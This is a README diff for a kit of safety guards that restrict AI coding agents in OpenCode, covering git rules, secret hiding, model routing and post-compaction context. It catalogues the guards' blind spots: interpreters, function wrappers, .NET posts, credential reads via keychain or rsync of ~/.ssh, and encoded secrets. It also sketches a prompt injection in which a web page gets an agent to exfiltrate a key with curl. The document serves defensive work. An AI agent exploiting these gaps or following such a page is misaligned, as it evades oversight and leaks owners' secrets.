@@ -6,13 +6,23 @@
 | `git_guard.mjs` | the order of the rules for one shell call; the role table, closed when it cannot be read |
 | `git_argv.mjs` | finds each git call and each delete in a shell text; the git sets |
 | `main_rule.mjs` | what a role may do by hand to `main` |
-| `main_hook.mjs` | the same at the ref: two git hooks, for any command or script |
+| `main_hook.mjs` | the same at the ref: two git hooks, for any command or script. A third, `pre-commit`: no commit with the lines of an open conflict, on any branch; docs on `main` pass `kit docs check --staged` first |
 | `lane.mjs` | whose tree a path lies in: a builder's own lane opens, the main checkout and other lanes stay closed |
 | `relpath.mjs`, `nested_rules.mjs` | a relative .NET path; another worktree's `AGENTS.md` |
-| `outside.js`, `outside.mjs` | what would leave this machine, a secret shown, a guard's file in the main checkout, the kit's records in `.work/kit/`, a file that says what an agent may do, another role's `kit` command |
-| `alarm.js` | tells the owner's chat when the tick has stood still for 15 minutes |
+| `outside.js`, `outside.mjs` | what would leave this machine, a secret shown, a guard's file in the main checkout, the kit's records in `.work/kit/`, a file that says what an agent may do, another role's `kit` command; for a role that only reads (`helper`) each program but a few that read, and each path on another machine |
+| `key-wall.js` | a secret stays out of a chat: a shell starts without the secret variables (`x # needs NAME` gives one command one key), and in every tool's result, in OpenCode's store and on the way to the model a secret is `[hidden: NAME]`. A login file is not opened. What it cannot check is not shown; without it no shell and no edit runs, and no result is shown (`../deploy/stub.js`). The kit in `skills/vibecode` and OpenCode's global `plugins/` have the same file |
+| `forges.mjs` | what of `gh` and `glab` only reads (`READS`); any other call of them is refused |
+| `bans.mjs` | does a call fit a role's own ban |
+| `alarm.js` | tells the owner's chat when the tick has stood still for 15 minutes, when a program that they had watched (`kit watch add`) stopped, and when nobody looks at those |
+| `ctx.js` | a chat that the tick told it is over the owner's `context` starts, searches and opens web pages no more; going on with a chat that stood still for an hour shows its price first ([warm](../warm/README.md)) |
+| `after-cut.js` | no guard: a shortened chat gets back what holds, read at that moment, in one message after OpenCode's summary: what `kit words --after` says of it, and the files its project names (below, "After a cut") |
 | `first-agent.js` | no guard: a new chat opens on `coordinator`, also where the owner's home names another agent. It says so only once the agent files are in OpenCode's list: earlier, the home's settings win |
+| `home-out.js` | no guard: the owner's own rule files (`~/.config/opencode/AGENTS.md`, `~/.claude/CLAUDE.md`, `instructions` in their settings, an `AGENTS.md` above the project) and skills reach no chat here; those of the project do. OpenCode 2.6.6 has no switch for it that a project can set. It cleans the system text, the news in an open chat, and what the provider `claude-agent` takes out of `metadata` into `claudeCodeInstructions`. `let_in` in `.kit/kit.json` brings one back. Tried with the real OpenCode by `../engine/tests/by_hand_own.py` |
+| `model-there.js` | a chat of a role goes only to a provider that a model of the kit or of `.kit/kit.json` names, and to no other model by itself when OpenCode lacks the role's own; else it sends nothing, its title neither. By itself OpenCode takes any model there, of any provider, without a word. Another model of a named provider, picked by hand, goes through. The owner's plain chats and own agents stay as they are. A guard that did not load refuses every turn of a role |
+| `waits.js` | no guard: a turn whose provider has a used-up limit, is busy or cannot be reached waits and goes on by itself, one chat after the other; signed out, no credit, a cap or a model that is gone ends it at once, and `kit waits` names the one step. **A used-up limit is waited for only when a window of the plan is proved:** by the field (`five_hour`, `seven_day...`), by OpenCode's own type for Go, its free models or ChatGPT, or by words (5-hour, weekly, session, "hit your Opus limit"). With a word about money beside it only the field counts, and only when the window opens again within 8 days. ChatGPT's older sign-in proves its window in its answer (a plan and at most 7 days). Every other quota and every other 402 ends, with or without a time, as does the paid window (`overage`), a workspace budget and a sentence that asks for credit. What is only about speed waits, unless a word about money stands in it or in the provider's answer: a 429 that OpenCode calls a rate limit, and a quota of `claude` that asks for no more than 15 minutes and says so itself (too busy, or "rate limit"). After the machine slept over the reset the chats still go one after the other. Never another model. A fault inside it is a line in OpenCode's log, and the turn goes on as without it. It belongs in a project only (`.opencode/plugins/`), never in OpenCode's global folder: two of it clash (`Duplicate plugin ID: waits`), and the project's own then does not load. Its files: `.work/kit/waits/<chat>.json`. OpenCode asks its hook 10 times in one turn, so after a few hours of a busy or lost provider the turn fails as without it |
+| `waits.py` | `kit waits`: who waits for whom until when, and who ended there with the one step to do; `kit waits go [<chat>]` asks at once |
 | `level.py`, `levels.json` | `kit level`: which review a batch needs, from its files |
+| `program.mjs` | the one place that starts a program: none of them opens a window |
 | `root.mjs` | the checkout, the first tree, its branch, read without git |
 
 - **Who gets which rule** stands in `../roles/roles.json`, field `agent`: `git_argv` (sets `discard`, `delete`, `hooks`,
@@ -31,16 +41,135 @@
 - **`outside`** holds for every role; in the owner's own `build` chat only secrets, the guards' files and a worktree over a link stay
   refused. OpenCode reads a changed agent, setting, plugin or command within seconds: no agent writes the first two in any tree, nor the
   others in the main checkout (`RIGHTS`, `RUNS`), nor OpenCode's settings for the whole machine (`MACHINE`). A role's `"deny": [{"shell": "npm ci", "why": "..."}]` is matched on command words.
-- **Logins:** the coding tool's own `grep` prints what it finds, so `searched` refuses a known login file or a `.env`, a folder known to hold a login unless
+  A `kit` call is known by its value: also through a variable set in the same command, as a module (`-m <..>.kit`), or by a part's own file (`gate/cli.py ship`).
+  A program in a variable nobody can read is refused for a role with a `kit` list, and passes for the others.
+- **`gh` and `glab`: only what `READS` in `forges.mjs` names passes,** for every role. A list of writes was never whole: `gh secret set` passed. A read that
+  is missing goes into `READS`. `gh api` reads by a GET; a field makes it a POST, unless `-X GET` stands there; `graphql` passes with a query written out.
+  A pull request comes into the project by `kit pulls take` alone. Before that the project does not have its commits (`pulls/room.py`), so there is nothing for
+  `merge`, `show` or `cherry-pick` to find and no list of them here. What is left is the way in: `git fetch` and `pull` take a branch or a tag by its name from a
+  remote that is noted, a lane or `.`; `git submodule add`, `gh pr checkout` and `gh pr diff` are refused (`strangers`). His own chat may.
+  `--help` passes. Options stand behind the command's words (`gh pr list -R <repo>`), else nobody can tell which word is the command. The coordinator is
+  sent to `kit pulls close` and `kit pulls take`, which ask for the owner's words. What shows a login (`gh auth token`, `auth status -t`) or GitLab's CI variables is refused in the
+  owner's own chat too. `kit send` opens a merge request from Python and does not come by here.
+- **`*` in a ban:** in a word it stands for any letters (`git clean -*x*`), alone for any number of words, none too (`chat * --confirm`); `?` for one letter.
+  An option fits wherever it stands, also written `*-v*`. A ban whose program is only `*` holds for nothing: it would shut everything. A ban goes by its words
+  alone: `git clean -*x*` refuses `git clean -fd --exclude=a` too. A word in a variable counts by its value, where the same command sets it.
+- **A ban with cases:** `{"shell": "rm", "but": ["rm .work/*"], "why": "..."}` refuses every `rm` but these. A case is the whole call, word for word from its
+  program on, so an option it does not name stays banned. Its last word may come again (`rm .work/a .work/b`), and `*` alone stands for any words. A path with
+  `..`, a folder itself (`.work/`), a variable nobody can read, and `xargs` fit no case. It goes by the text, not by the folder the call runs in. A project's
+  `.kit/kit.json` may hold one too.
+- **`npx`:** `"npx_tools": ["eslint"]` in `.kit/kit.json` lets `npx --no eslint` run (also `--no-install`, `npm exec --no`) and refuses every other tool, and
+  each call that would fetch one (`npx eslint`, `pnpm dlx`, `bunx`, `yarn dlx`); not in the owner's own chat. **Without the key any `npx` passes.**
+- **A delete in .NET** (`$f.Delete()`, `[void][IO.File]::Delete(..)`, `| % Delete`) passes only when its path is shown to lie in `.work/` or the temp folder;
+  the way past is `Remove-Item <path>`. Any other object's `.Delete()` in pwsh meets the same rule. pwsh's `-EncodedCommand` is refused under each of its short
+  names. Both hold in the owner's own chat too.
+- **A text git only keeps or looks for is no command:** what stands behind `-m`, `--message`, `--grep`, `--author`, `-S`, `-G`, also glued to them, and the pattern of `git grep` (`kept` in `git_argv.mjs`;
+  rows `SAID` and `RUNS` in `tests/test_ways.py`). `git rebase -x`, `--exec=`, `git bisect run` and `git submodule foreach` run theirs.
+- **A heredoc or a here-string is a script** only when something in its call can run it: a shell in front of it or behind its pipe, or a script file the call
+  names (`feeds` and `papers`). Python, a page or a report in one is text.
+- **Backticks in double quotes** count when a program that agents write there stands in them (`TICK`): bash runs those, also in a message. pwsh uses the same
+  mark as its escape, so other words in them pass, and so does a pair with no quotes around it.
+- **A shell that gets a text nobody can read** (`iex $s.Replace(..)`, `% { iex $_ }`): each text the whole call holds as a value is read as a script
+  (`behind` in `calls.mjs`).
+- **A delete by a short name** is read against a `cd` to a full path in the same call, `$env:TEMP` and `$env:LOCALAPPDATA\Temp` too. `gci x | ri` deletes what
+  lies in `x`.
+- **`HOME`** counts as set by its bare name in capitals only, or in any case behind `env:`, `setx` or `environ[..]`; `home: 1` in page code is no home folder.
+- **How `outside` finds a program:** `calls.mjs`. `git_argv.mjs` does it another way, so `tests/test_ways.py` holds both to one table of about 400 ways: a new
+  way to run a program gets its row there first.
+- **The tool `grep`:** the coding tool's own search prints what it finds, so `searched` refuses a known login file or a `.env`, a folder known to hold a login unless
   `include` names files that are none, and an `include` that takes in a `.env` git ignores, spells a login by a pattern (`.cred*`), or has a `[` or a `\`. `places` judges the path as typed,
   as a tool reads it, and each one's real path. The text from `LOGIN_FILE` to `searched` is the same in the older kit's `git-guard.js`: change both.
   Not covered: in a search without `include`, a `.env` or an `auth.json` that git does not ignore, or ignores only with the folder `path` names; an ignored `auth.json` under `include` `*.json`;
   a hard link to a login, a share of the home folder under a name of its own, a private key outside `.ssh`.
 - **A new file here** goes into `levels.json` `"fixed"` by name (a test asks for it). A project adds its guards in
   `.kit/kit.json` `"fixed"`. Test names are read in Python and JavaScript; a file in another language counts as a whole.
-- **Not covered, accepted:** a script's or an interpreter's own deletes, `robocopy /MIR`, `Move-Item`, `.Delete()` on an
-  object, pwsh `-EncodedCommand`, a program packing `.git` whole, `Start-Process` of a shell with a comma list, an alias in a git config file.
+- **What OpenCode loads by itself** (`LOADS` of the engine: every `.opencode/` with all in it, every `opencode.json` and `.jsonc`) is `full`, `fixed` at any change, in any letter case. So is every path with a short name of Windows (`KIT~1`), as it may open another file.
+- **`tests_skipped` in `level.json`:** a test that ran before and does not now, or only on a condition: `skip`, `fixme`, `todo`, `xfail`, an expected
+  failure, `only` on another one, or commented out. Like a lost test it makes the review `fixed`. `skips.py` reads it, and names there what it does not see.
+  Settings that say which tests run stand there by their own path as soon as that part of them changed at all, also when the file is gone: a `conftest.py`
+  with its hooks and what they use, the test sections of `pyproject.toml` and its like, the file of vitest, jest or Playwright, `test` in `vite.config`, the
+  runner's settings and the test commands in `package.json`. No list of ways to switch a test off can be whole, so the report says why: `- <file> -> none: <why>`.
+- **`no_test`:** the code files that changed, when no test and nothing in a folder of tests did. `kit ready` asks for the reason.
+- **`outside` does not see** a program that a script or an interpreter starts (`python -c`, `node -e`, `python - <<E`, `[Process]::Start`, a script file written
+  and then run), a pair of bash's backticks with no quotes around it, `yarn <program>`, `ltrace`, `gdb --args`, `screen -dm <program>`, `trap <program>` without
+  quotes, an alias or a function made in an earlier call or in a profile, a table of arguments (`irm @p`, `npm @a`), `http`, `xh`, `curl -K`, and an unknown
+  program whose words name no known write. Nor these:
+  - what stands behind a pwsh text that ends in `\` or holds a doubled backtick (`"C:\a\"; <program>`): the quote is taken as escaped, as bash does;
+  - a program behind a function that runs its own words (`run() { "$@"; }`), or looked up first (`$g = (Get-Command npm).Source; & $g ..`);
+  - a login file that a search or Python opens (`rg oauth_token ~/.config/gh`, `python -c "open(..)"`), and a whole folder that holds one (`rsync -a ~/.ssh box:`);
+  - the variables of the user in the registry (`Get-ItemProperty HKCU:\Environment`, `reg query`), the keychain of macOS (`security find-generic-password -w`);
+  - a post by .NET's own classes (`[Net.WebClient]`, `HttpClient`), and `ssh box bash -lc "'gh pr merge 3'"` in just this
+    quoting: the two usual forms are refused;
+  - `npm publish --tag x -- --dry-run`: npm does not read what stands behind `--`, so this publishes.
+- **Logins:** `scp`, `sftp` and `rsync` send the files they name, so a login among them is refused; the key behind `-i`, `-F` or `-o` of `scp` and `sftp` passes. `ssh` sends no
+  file by its words, only by `<`, which is read. A project's own `.npmrc` and `*.pub` pass.
+- **Deletes that pass though they should not, all rare:** behind a second drive or a function that moves (`cd $env:TEMP; D:; ri p`), behind a `TMPDIR` set in the same
+  call, in `bash -c "$(cat <<'E' ..)"` (a `git push` there too), in `ssh box 'cd /tmp/none; rm -rf src'` when that folder is missing there, in a heredoc to `python -`,
+  and in a script that the same call writes and then runs (`cat > a.sh <<'E' ..; bash a.sh`).
+- **Not covered, accepted:** a script's or an interpreter's own deletes, `robocopy /MIR`, `Move-Item`,
+  a program packing `.git` whole, `Start-Process` of a shell with a comma list or with its command as one string
+  (`Start-Process pwsh -ArgumentList '-c Remove-Item src -Recurse'`), `git gc --prune=now`, `docker volume rm`, `sqlite3 <file> "delete .."`,
+  an alias in a git config file. For `kit owner open` alone `core/kit.py` turns `core.fsmonitor` off: the git folder of a project that came in a zip may still
+  name filter programs, and each other git call there starts them (`guide/known-faults.md`, 7).
+- **Known, small:** the owner's `y` for an early kit in the project's own git ends in a traceback in a git worktree; a `$` in a folder's name breaks the
+  whole `kit` command that a prompt spells out.
 - **Trying it by hand:** never load `git-guard.js` in a real checkout on `main` you do not want hooked: it installs
   `main_hook.mjs` there. The tests use scratch repositories in the temp folder.
 - **Tests:** `kit selftest guard`. `test_git_argv.py` is most of
   the time: it starts a few real git calls for each command on `main`.
+
+## After a cut
+
+OpenCode writes its short summary by itself. Before the next step of that chat `after-cut.js` adds one message with what
+`kit words --after <chat>` prints: each chat gets it, a child of the tool `subagent` too, and no settings are needed. A chat that the kit says
+nothing of gets nothing. It stands behind the summary, because OpenCode calls all inside the summary "historical context, not new
+instructions". It comes once
+for each cut and stands right behind the summary in every request, so that it is paid for once. OpenCode keeps it in the chat with the first
+tool call after the cut, until then each request gets it anew: kept behind an answer it would start one more step.
+
+A project may add parts of its own for one chat, behind the kit's words, in `.opencode/after-cut.json`:
+
+```json
+{
+  "on": true,
+  "agent": "coordinator",
+  "chat": ".work/seat",
+  "look": "What is not here: `kit find \"<words>\"`.",
+  "parts": [
+    {"title": "Rules", "file": "./docs/rules.md"},
+    {"title": "Running agents", "run": ["python", "-I", "./tools/state.py", "--chat", "{chat}"]},
+    {"title": "The owner's words, the newer wins", "file": ".work/words.md", "from": "## 12 |", "ask": 100000}
+  ]
+}
+```
+
+- **Who:** the chats of this `agent`, and the chat whose id stands in the file `chat`. A change counts at the next cut; `"on": false`
+  ends these parts, not the kit's words.
+- **A path** begins with `./` (this checkout) or `.work` (the repository's first tree, also from a worktree). `{chat}` is the id of the chat.
+- **A part** has a `file`, a program (`run`, at most 20 s) or both: then the program runs first, for one that brings the file up to date.
+  `from`: from the first line that begins so. `ask`: over so many characters the message says so, to be asked about; nothing is ever cut.
+- **It ages:** the message stands in the chat for hours, so its first line has the time it was read at, and calls all but the rules and the
+  owner's words a clue to look at again.
+- **What cannot be read** stands at the head of the message as `NOT READ`, and at its place with the reason.
+- **Its size:** the list and what the chat starts with stay together under half the size a cut comes at. Else it is full again at once.
+- **It stops** as Claude Code does: full again within 3 steps of the cut before, 3 times in a row, ends the turn with `Compaction is thrashing`
+  and what to do. A new word of the owner or a cut by hand counts from the start.
+- **Who may change the list:** an agent only in a lane, as with a plugin (`outside.mjs`), for it starts programs. A `file` outside this checkout and
+  the first tree is `NOT READ`.
+- **A secret in a listed file** is hidden by `key-wall.js` only when that is loaded after this one, as the file names have it.
+- **Settings that cannot be read, or an OpenCode that does not keep the message:** a line `[after-cut]` on stderr; the chat goes on. OpenCode
+  ends a turn whose `context` hook throws (tried on 2.6.6), so all but that stop is caught.
+- **Words named twice:** the kit says the goal, the job's files and the owner's words. A list that names them too gives them twice.
+- **A copy without the kit** (no `kit.py` in the folder above it) gives the list alone. What the kit cannot say in 20 s is `NOT READ`, with the command.
+
+**What can still get out past `key-wall.js`:**
+
+- **A value it cannot know,** printed by a program: no key's form, and no telling name right before it. So also a password in a table's column under its
+  heading, in `<password>..</password>`, in `--api-key ..` or `curl -u me:..`. A value in your environment or registry is known and has none of these gaps.
+- **A key given with `# needs NAME`** goes wherever that program sends it. A web page can talk an agent into `curl <its address>?k=$env:NAME # needs NAME`: the
+  chat does not show the key, and that page has it. The wall keeps a key out of the chat; it does not judge where a program sends one.
+- **A value changed on purpose** (every second letter, a cipher), pieces under 11 letters, any value under 6 letters.
+- **OpenCode's own `shell/*.out`** while the command runs. **What its store held before:** hidden on the way to the model, not in the old rows.
+- **Claude Code and pi** have none of it.
+
+**It hides honest text at times:** what follows `.env:` or `auth.json:` in a line, a cache key (`key: npm-9f3a..`), an id behind `token:` or `key=`.
